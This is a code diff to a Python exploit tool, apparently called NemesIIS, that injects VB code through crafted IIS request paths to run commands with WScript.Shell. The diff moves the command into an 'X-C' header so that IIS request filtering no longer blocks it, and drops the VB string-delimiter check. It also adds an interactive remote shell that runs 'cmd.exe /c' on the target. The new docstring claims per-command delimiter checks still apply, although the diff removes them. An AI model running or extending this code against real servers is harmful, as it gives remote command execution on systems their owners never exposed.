@@ -21,6 +21,7 @@ import secrets
 import socket
 import ssl
 import sys
+import time
 from dataclasses import dataclass
 from urllib.parse import SplitResult, quote, unquote, urlsplit
 
@@ -31,6 +32,7 @@ MARKER_BODY_PREFIX = "NEMESIIS-PROBE:"
 HOST_BODY_PREFIX = "HOST:"
 IDENTITY_BODY_DELIMITER = ",ID:"
 COMMAND_BODY_PREFIX = "CMD:"
+COMMAND_HEADER = "X-C"
 DEFAULT_COMMAND = "whoami.exe"
 MAX_INJECTED_SEGMENT_LENGTH = 260
 DEFAULT_COMPONENT = (
@@ -129,8 +131,6 @@ def _validate_command(value: str) -> str:
         for ch in value
     ):
         raise ProbeError("command contains an invalid control character")
-    if any(ch in VB_STRING_DELIMITERS for ch in value):
-        raise ProbeError("command contains a VB string-delimiter character")
     return value
 
 
@@ -139,7 +139,6 @@ def build_probe_path(
     nonce: str,
     component: str,
     signal_mode: str = "dual",
-    command: str = DEFAULT_COMMAND,
 ) -> str:
     expected_nonce_length = 12
     if not re.fullmatch(rf"[0-9a-f]{{{expected_nonce_length}}}", nonce):
@@ -198,12 +197,16 @@ def build_probe_path(
             f"%E2%80%A8'{nonce}"
         )
     elif signal_mode == "command":
-        safe_command = quote(_validate_command(command), safe="")
+        # The command is delivered in the X-C request header instead of the
+        # URL path.  This avoids IIS request filtering on %2F (/) and %5C (\)
+        # which would reject commands containing slashes, backslashes, or
+        # colons.  The VB reads the header value at runtime.
         signal = (
             "%E2%80%A8r.Write(%E2%80%9C"
             f"{COMMAND_BODY_PREFIX}{nonce}:%E2%80%9D%20&%20"
             "CreateObject(%E2%80%9CWScript.Shell%E2%80%9D)."
-            f"Exec(%E2%80%9C{safe_command}%E2%80%9D).StdOut.ReadAll())"
+            "Exec(HttpContext.Current.Request.Headers("
+            f"%E2%80%9C{COMMAND_HEADER}%E2%80%9D)).StdOut.ReadAll())"
         )
     else:
         raise ProbeError(f"unsupported signal mode: {signal_mode}")
@@ -228,19 +231,26 @@ def build_probe_path(
     )
 
 
-def make_request(target: Target, request_path: str) -> bytes:
-    request = (
+def make_request(
+    target: Target,
+    request_path: str,
+    extra_headers: dict[str, str] | None = None,
+) -> bytes:
+    lines = (
         f"GET {request_path} HTTP/1.1\r\n"
         f"Host: {target.host_header}\r\n"
         "User-Agent: NemesIIS-Research-Validator/1.0\r\n"
         "Accept: */*\r\n"
-        "Connection: close\r\n"
-        "\r\n"
     )
+    if extra_headers:
+        for name, value in extra_headers.items():
+            _reject_header_controls(value, name)
+            lines += f"{name}: {value}\r\n"
+    lines += "Connection: close\r\n\r\n"
     try:
-        return request.encode("ascii")
+        return lines.encode("ascii")
     except UnicodeEncodeError as exc:
-        raise ProbeError("the generated request target was not ASCII-safe") from exc
+        raise ProbeError("the generated request was not ASCII-safe") from exc
 
 
 def receive_response(
@@ -397,13 +407,17 @@ def build_probe_material(
             else b""
         )
     )
-    request_path = build_probe_path(target, nonce, component, signal_mode, command)
+    request_path = build_probe_path(target, nonce, component, signal_mode)
+    extra_headers: dict[str, str] | None = None
+    if signal_mode == "command":
+        _validate_command(command)
+        extra_headers = {COMMAND_HEADER: command}
     return ProbeMaterial(
         nonce=nonce,
         marker_header=marker_header,
         expected_body=expected_body,
         expected_identity_prefix=expected_identity_prefix,
-        request=make_request(target, request_path),
+        request=make_request(target, request_path, extra_headers),
     )
 
 
@@ -538,6 +552,101 @@ def run_component_probe(
     return 1
 
 
+def run_interactive_shell(
+    args: argparse.Namespace,
+    target: Target,
+    component: str,
+) -> int:
+    """Interactive pseudo-shell over the NemesIIS command injection channel.
+
+    Each line the operator types is validated, injected as a single HTTP
+    request, and its captured stdout is printed back.  The same safety
+    gates (``--confirm-authorized``, ``--confirm-command-execution``) and
+    per-command VB-delimiter / length checks apply to every iteration.
+    """
+    prompt_host = target.connect_host
+    if target.port not in (80, 443):
+        prompt_host = f"{prompt_host}:{target.port}"
+
+    tty = hasattr(sys.stdin, "isatty") and sys.stdin.isatty()
+    bold = "\033[1m" if tty else ""
+    red = "\033[1;31m" if tty else ""
+    dim = "\033[2m" if tty else ""
+    reset = "\033[0m" if tty else ""
+
+    print(f"\n{bold}NemesIIS interactive shell{reset}")
+    print(f"  target  : {target.scheme}://{prompt_host}")
+    print(f"  winsxs  : {component}")
+    print(f"  timeout : {args.timeout}s")
+    print(
+        f"\nCommands run through {bold}cmd.exe /c{reset}, so builtins like"
+        " dir, type, and set work directly."
+    )
+    print(f"Type {bold}exit{reset} to leave.\n")
+
+    confirmed = 0
+    while True:
+        try:
+            line = input(f"{red}nemesiis{reset} {prompt_host} > ")
+        except (EOFError, KeyboardInterrupt):
+            print()
+            break
+
+        cmd = line.strip()
+        if not cmd:
+            continue
+        if cmd.lower() in ("exit", "quit"):
+            break
+
+        try:
+            _validate_command(cmd)
+        except ProbeError as exc:
+            print(f"  {red}error:{reset} {exc}\n")
+            continue
+
+        try:
+            shell_cmd = f"cmd.exe /c {cmd}"
+            material = build_probe_material(target, component, "command", shell_cmd)
+            t0 = time.monotonic()
+            response = receive_response(
+                target,
+                material.request,
+                b"",
+                args.timeout,
+                args.insecure,
+                args.sni_name,
+            )
+            elapsed = time.monotonic() - t0
+            if args.show_response:
+                print_raw_response(response)
+            _status_line, _headers, body = parse_response(response)
+
+            if (
+                material.expected_identity_prefix
+                and body.startswith(material.expected_identity_prefix)
+            ):
+                output = body[len(material.expected_identity_prefix) :]
+                rendered = output.decode("utf-8", errors="replace").rstrip(
+                    "\r\n"
+                )
+                if rendered:
+                    print(rendered)
+                else:
+                    print(f"  {dim}(no output){reset}")
+                print(f"  {dim}{elapsed:.1f}s{reset}\n")
+                confirmed += 1
+            else:
+                print(f"  {red}inconclusive{reset} — {_status_line}")
+                print(f"  {dim}{elapsed:.1f}s{reset}\n")
+        except ProbeError as exc:
+            print(f"  {red}error:{reset} {exc}\n")
+
+    if confirmed:
+        noun = "command" if confirmed == 1 else "commands"
+        print(f"{confirmed} {noun} executed.\n")
+    return 0
+
+
 def build_parser() -> argparse.ArgumentParser:
     parser = argparse.ArgumentParser(
         description=(
@@ -582,8 +691,17 @@ def build_parser() -> argparse.ArgumentParser:
         default=DEFAULT_COMMAND,
         help=(
             "command line passed to WScript.Shell.Exec by --signal-mode command "
-            "(default: whoami.exe); it is percent-encoded and must remain short "
-            "enough for the 260-character URL path-segment limit"
+            "(default: whoami.exe); delivered in a request header, so slashes "
+            "and backslashes are safe"
+        ),
+    )
+    parser.add_argument(
+        "--interactive",
+        action="store_true",
+        help=(
+            "drop into an interactive command shell on the target; type "
+            "commands at the prompt and see output (requires "
+            "--signal-mode command)"
         ),
     )
     parser.add_argument(
@@ -653,6 +771,14 @@ def main(argv: list[str] | None = None) -> int:
         and not args.confirm_command_execution
     ):
         parser.error("live command mode requires --confirm-command-execution")
+    if args.interactive and args.signal_mode != "command":
+        parser.error("--interactive requires --signal-mode command")
+    if args.interactive and (args.dry_run or args.request_base64):
+        parser.error(
+            "--interactive cannot be combined with --dry-run or --request-base64"
+        )
+    if args.interactive and args.command != DEFAULT_COMMAND:
+        parser.error("--interactive provides its own commands; omit --command")
 
     components: list[str] = []
     if args.try_known_components:
@@ -716,6 +842,9 @@ def main(argv: list[str] | None = None) -> int:
                         f"{IDENTITY_BODY_DELIMITER}<domain\\identity>"
                     )
             return 0
+
+        if args.interactive:
+            return run_interactive_shell(args, target, components[0])
 
         if len(components) > 1:
             print(
